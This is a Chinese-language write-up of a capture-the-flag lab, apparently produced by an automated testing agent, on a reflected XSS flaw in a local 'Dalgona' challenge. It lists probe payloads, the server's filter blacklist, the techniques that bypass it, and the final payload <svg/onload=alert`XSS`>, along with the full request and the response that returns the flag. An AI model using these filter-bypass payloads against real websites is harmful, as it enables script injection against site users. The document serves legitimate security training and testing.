@@ -1,0 +1,171 @@
+# XSS 渗透测试报告
+
+## 1. 概述
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32786/ |
+| 测试类型 | 反射型 XSS 漏洞利用 |
+| 测试日期 | 2026-12-03 |
+| 后端技术栈 | Werkzeug/1.0.1 Python/2.7.18 |
+| 最终结果 | 成功获取 Flag |
+
+**Flag**: `flag{0f8d7152-07c4-4be5-a744-e356fafc5a8e}`
+
+## 2. 任务规划
+
+对目标执行系统性 XSS 渗透测试，方法论分四个阶段：
+
+1. **源码获取与输入点定位** — 获取 / 和 /page 端点 HTML 响应体，识别用户可控输入点
+2. **静态资源与过滤线索分析** — 检查 CSS/JS 资源是否泄露过滤规则信息
+3. **反射探测与过滤边界映射** — 通过梯度 payload 测试确定服务端黑名单
+4. **绕过构造与 Flag 提取** — 针对已映射的过滤规则构造有效 payload
+
+## 3. 侦察阶段
+
+### 3.1 根路径 /
+
+- 请求：`GET http://127.0.0.1:32786/`
+- 响应：200 OK，Body 1090 bytes
+- 页面为 "Dalgona Challenges" 着陆页，包含一个无 action 属性的 `<form class="box-form">`，无 input/textarea/select 元素
+- 无内联 `<script>` 标签，无 DOM sink（innerHTML/document.write/eval/location）
+- 唯一交互元素为 `<a href="page">` 链接指向 /page
+
+**结论**：/ 端点零个用户可控输入点，不存在 XSS 攻击面。
+
+### 3.2 /page 端点
+
+- 请求：`GET http://127.0.0.1:32786/page?name=test_baseline_xss_probe`
+- 响应：200 OK
+- `name` GET 参数值被原样反射到 HTML body 中，位置在 `<input>` 标签闭合后、`</form>` 之前
+- 反射上下文为 HTML 标签体外，可直接注入任意 HTML 标签
+- 响应头包含 `X-XSS-Protection: 0`（浏览器 XSS 过滤器已禁用）
+- 页面引用 CSS 文件 `static/css/xss/xss13.css`，暗示过滤逻辑对应 xss-labs Level 13
+
+**结论**：/page 端点存在反射型 XSS 攻击面，输入点为 `name` GET 参数。
+
+### 3.3 静态资源分析
+
+| 资源路径 | 状态码 | 说明 |
+|----------|--------|------|
+| /page/static/css/xss/xss13.css | 404 | 文件不存在，仅为命名暗示 |
+| /page/static/css/style.css | 404 | 不存在 |
+| /static/css/style.css | 200 | 纯样式，无过滤逻辑 |
+| /static/css/xss/index.css | 200 | 纯布局，无注释线索 |
+
+**结论**：CSS 文件不包含服务端过滤规则信息，过滤逻辑由后端 Python 代码实现。
+
+## 4. 过滤规则映射
+
+通过梯度 payload 探测确定完整过滤规则：
+
+### 4.1 黑名单（被过滤）
+
+| 过滤项 | 测试 Payload | 服务端响应 |
+|--------|-------------|-----------|
+| `script` 关键字 | `<script>alert('XSS')</script>` | "Sorry you can't use: 'script'" |
+| 单引号 `'` | `<img src=x onerror=alert('XSS')>` | "Sorry you can't use: '''" |
+| `onerror` 事件 | `<img src=x onerror=\`XSS\`>` | "Sorry you can't use: 'onerror'" |
+| `onmouseover` 事件 | `<body onmouseover=\`XSS\`>` | "Sorry you can't use: 'onmouseover'" |
+| 空格 ` ` | `<svg onload=alert\`XSS\`>` | "Sorry you can't use: ' '" |
+
+### 4.2 白名单（未被过滤）
+
+| 允许项 | 验证方式 |
+|--------|---------|
+| `svg` 标签 | 未触发 Sorry 消息 |
+| `onload` 事件 | 使用 `/` 替代空格后成功通过 |
+| `alert` 关键字 | 纯文本 `alert\`XSS\`` 被原样回显 |
+| 反引号 `` ` `` | 成功替代单引号使用 |
+| `<`、`>`、`=`、`/` | payload 中正常使用未触发过滤 |
+| `%0A`（换行符） | 可替代空格通过过滤 |
+
+### 4.3 绕过策略
+
+| 约束 | 绕过手法 |
+|------|---------|
+| 空格被过滤 | 使用 `/` 作为 HTML 属性分隔符（`<svg/onload=...>`），或使用 `%0A` |
+| 单引号被过滤 | 使用反引号作为 JS 字符串定界符（`` alert`XSS` ``） |
+| `onerror`/`onmouseover` 被过滤 | 使用 `onload`（不在黑名单中） |
+| `script` 关键字被过滤 | 使用事件属性注入，不依赖 `<script>` 标签 |
+
+## 5. 漏洞利用
+
+### 5.1 成功 Payload
+
+```
+<svg/onload=alert`XSS`>
+```
+
+### 5.2 完整 HTTP 请求
+
+```http
+GET /page?name=%3Csvg%2Fonload%3Dalert%60XSS%60%3E HTTP/1.1
+Host: 127.0.0.1:32786
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+```
+
+### 5.3 服务端响应（关键片段）
+
+```http
+HTTP/1.0 200 OK
+Content-Type: text/html; charset=utf-8
+X-XSS-Protection: 0
+Server: Werkzeug/1.0.1 Python/2.7.18
+Content-Length: 984
+
+    <html>
+        <head>
+            <link rel="shortcut icon" href="static/assets/fav-icon.png">
+            <link rel="stylesheet" type="text/css" href="static/css/style.css">
+            <link rel="stylesheet" type="text/css" href="static/css/xss/xss13.css">
+            <title>Dalgona - Triangle</title>
+        </head>
+
+        <article class="widget widget__login">
+        <div class="widget__content">
+            <div class="box">
+                <form class="box-form">
+                    <img class="text-img" src="static/img/logo5_white.png">
+
+                    <div class="solution-text"><img src="static/img/cookies/success_triangle.png" alt="Correct" width="150" height="150"><br>Congratulations!<p> Here is the flag: flag{0f8d7152-07c4-4be5-a744-e356fafc5a8e}</div>
+                    <input type=text name=name placeholder="Enter your name..." > <svg/onload=alert`XSS`>>
+                </form>
+            </div>
+        </div>
+    </html>
+```
+
+### 5.4 验证确认
+
+- 响应体包含 `success_triangle.png` 图片，服务端判定验证通过
+- 响应体直接返回 Flag 字符串
+- Payload 在响应体中完整回显，未被截断或编码
+
+## 6. 风险记录
+
+已通过 cybersecurity-risk 工具落库：
+
+| 字段 | 值 |
+|------|-----|
+| 目标 | http://127.0.0.1:32786/page |
+| 类型 | xss |
+| 严重性 | HIGH |
+| 标题 | 反射型 XSS：name 参数未转义回显 / Reflected XSS via name parameter |
+| 请求文件 | /home/djx/yakit-projects/temp/http-request-4226162122.txt |
+| 响应文件 | /home/djx/yakit-projects/temp/http-response-3738963108.txt |
+
+## 7. 被排除的攻击面
+
+| 攻击面 | 排除依据 |
+|--------|---------|
+| / 根路径 XSS | 无任何用户可控输入点 |
+| DOM 型 XSS | / 和 /page 均无内联 JavaScript，无 sink-source 配对 |
+| 存储型 XSS | 仅发现 GET 参数反射，无 POST/存储机制 |
+| CSP 绕过 | 响应头未包含 Content-Security-Policy |
+
+## 8. 结论
+
+目标 http://127.0.0.1:32786/page 存在可利用的反射型 XSS 漏洞。服务端对 `name` GET 参数的输入实施了黑名单过滤（script 关键字、单引号、onerror、onmouseover、空格），但通过组合使用 `/` 替代空格、反引号替代单引号、选择不在黑名单中的 `onload` 事件处理器，成功构造有效 payload `<svg/onload=alert\`XSS\`>` 绕过全部过滤规则，触发脚本执行并获取 Flag。
+
+**最终 Flag**: `flag{0f8d7152-07c4-4be5-a744-e356fafc5a8e}`
